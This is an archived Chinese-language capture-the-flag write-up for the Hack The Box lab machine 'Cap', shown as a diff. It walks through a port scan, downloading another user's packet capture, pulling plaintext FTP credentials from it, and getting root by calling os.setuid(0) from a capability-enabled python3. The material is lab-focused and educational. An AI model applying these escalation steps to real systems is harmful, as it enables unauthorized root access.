@@ -1,0 +1,178 @@
+---
+title: HTB Cap
+author: the0n3
+blog_name: the0n3
+blog_url: https://the0n3.top/
+source_url: https://the0n3.top/posts/htb-cap
+published_at: '2027-01-02'
+archived_at: '2027-01-02'
+category: 10-ctf-writeups
+tags:
+- capabilities
+summary: HTB Cap 靶机 Writeup（Linux，Easy）：Web 服务提供 5 秒内的流量抓包下载，下载历史 pcap 用 Wireshark 分析，从 FTP 明文流量中直接拿到 nathan 凭证；SSH 登录后发现
+  python3 具备 setuid capability，通过 os.setuid(0) 直接...
+license: 版权归原作者所有
+content_hash: sha256:b1404c0def3074fe7249629d60af7bee26783ff8973bba736245e5b878cd92b9
+---
+
+> **原文标题**：HTB Cap
+> **作者 / 博客**：the0n3（[the0n3](https://the0n3.top/)）
+> **原文链接**：<https://the0n3.top/posts/htb-cap>
+> **发布日期**：2027-01-02 ｜ **归档日期**：2027-01-02
+> **版权声明**：本文归档仅用于网络安全技术学习与防原链接失效备份，版权归原作者所有。如原作者不希望被收录，请提交 Issue，我们将第一时间移除。
+
+---
+
+发布于: 2026-07-30 21:11
+· 更新于: 2026-11-23 19:58
+
+## 靶机信息
+
+靶机：Cap
+难度：easy
+系统：linux
+IP: 10.129.71.4
+
+关键词：capabilities、setuid、proc
+
+## 信息收集
+
+端口扫描
+
+```bash
+nmap 10.129.71.4
+
+PORT   STATE SERVICE
+21/tcp open  ftp
+22/tcp open  ssh
+80/tcp open  http
+
+nmap 10.129.71.4 -p 21,22,80 -sV
+
+PORT   STATE SERVICE VERSION
+21/tcp open  ftp     vsftpd 3.0.3
+22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.2 (Ubuntu Linux; protocol 2.0)
+80/tcp open  http    Gunicorn
+Service Info: OSs: Unix, Linux; CPE: cpe:/o:linux:linux_kernel
+```
+
+开放了21、22、80端口
+
+## ftp明文流量泄露
+
+访问80 web服务，可以下载5秒内的流量包
+
+![htb cap ftp明文流量泄露](./images/01.webp)
+
+burp 抓包，发现有一个请求是下载流量包的请求`GET /download/1`，扫描download目录
+
+还存在一个`/download/0`，文件大小10KB，下载下来看内容
+
+![htb cap 下载流量包](./images/02.webp)
+
+使用 Wireshark 分析流量，在 FTP 协议的 `USER` 和 `PASS` 报文中直接发现了明文凭证： nathan/Buck3tH4TF0RM3!
+
+![htb cap wireshark分析](./images/03.webp)
+
+ftp登录后，可以看到当前在 nathan 用户家目录
+
+![htb cap ftp登录](./images/04.webp)
+
+## setuid capability 提权
+
+尝试使用该凭证登录ssh，成功登录，只能看到极少进程信息（原因见下文）
+
+![htb cap 少量进程](./images/05.webp)
+
+在linux一般需要root权限才能抓取流量，回顾web入口处服务提供了5秒内流量抓取下载功能，发现web在常见的 /var/www/html 目录下，使用的 flask 框架，并且开启了debug模式
+
+![htb cap flask应用源码](./images/06.webp)
+
+关键：在 capture 函数中，使用python调用 `os.setuid(0)` 提升权限为 root，python具有setuid的能力
+
+```python
+@app.route("/capture")
+@limiter.limit("10 per minute")
+def capture():
+
+        get_lock()
+        pcapid = get_appid()
+        increment_appid()
+        release_lock()
+
+        path = os.path.join(app.root_path, "upload", str(pcapid) + ".pcap")
+        ip = request.remote_addr
+        # permissions issues with gunicorn and threads. hacky solution for now.
+        #os.setuid(0)
+        #command = f"timeout 5 tcpdump -w {path} -i any host {ip}"
+        command = f"""python3 -c 'import os; os.setuid(0); os.system("timeout 5 tcpdump -w {path} -i any host {ip}")'"""
+        os.system(command)
+        #os.setuid(1000)
+
+        return redirect("/data/" + str(pcapid))
+```
+
+验证，提权
+
+```bash
+nathan@cap:~$ python3
+Python 3.8.5 (default, Jan 27 2021, 15:41:15)
+[GCC 9.3.0] on linux
+Type "help", "copyright", "credits" or "license" for more information.
+>>> import os
+>>> os.setuid(0)
+>>> os.system('/bin/bash')
+root@cap:~# whoami
+root
+```
+
+![htb cap 提权成功](./images/07.webp)
+
+也可以通过更常规的枚举找到具有 setuid 能力的python3
+
+```bash
+getcap -r / 2>/dev/null
+```
+
+![htb cap setuid python3](./images/08.webp)
+
+发现靶机还有 setpriv ，获取完整 root shell 比较简单
+
+```bash
+nathan@cap:~$ python3
+Python 3.8.5 (default, Jan 27 2021, 15:41:15)
+[GCC 9.3.0] on linux
+Type "help", "copyright", "credits" or "license" for more information.
+>>> import os
+>>> os.setuid(0)
+>>> os.system('setpriv --reuid=0 --regid=0 --clear-groups /bin/bash')
+root@cap:~# id
+uid=0(root) gid=0(root) groups=0(root)
+root@cap:~#
+```
+
+## 隐藏进程原因
+
+查看 `/proc` 目录的挂载选项，可以看到 `/proc` 目录是以 `hidepid=2` 挂载的，普通用户无法查看其他用户的进程信息
+
+hidepid 选项说明：
+
+hidepid=0：所有人都能看到所有进程（默认）
+
+hidepid=1：用户只能看到自己的进程，但能看到其他用户的 /proc// 目录
+
+hidepid=2：用户只能看到自己的进程，完全看不到其他用户的进程信息
+
+```bash
+root@cap:~# mount | grep proc
+proc on /proc type proc (rw,relatime,hidepid=2)
+systemd-1 on /proc/sys/fs/binfmt_misc type autofs (rw,relatime,fd=28,pgrp=1,timeout=0,minproto=5,maxproto=5,direct,pipe_ino=26439)
+binfmt_misc on /proc/sys/fs/binfmt_misc type binfmt_misc (rw,nosuid,nodev,noexec,relatime)
+```
+
+![htb cap hidepid分析](./images/09.webp)
+
+标签:
+[#capabilities](/tags/capabilities/)
+
+推荐阅读
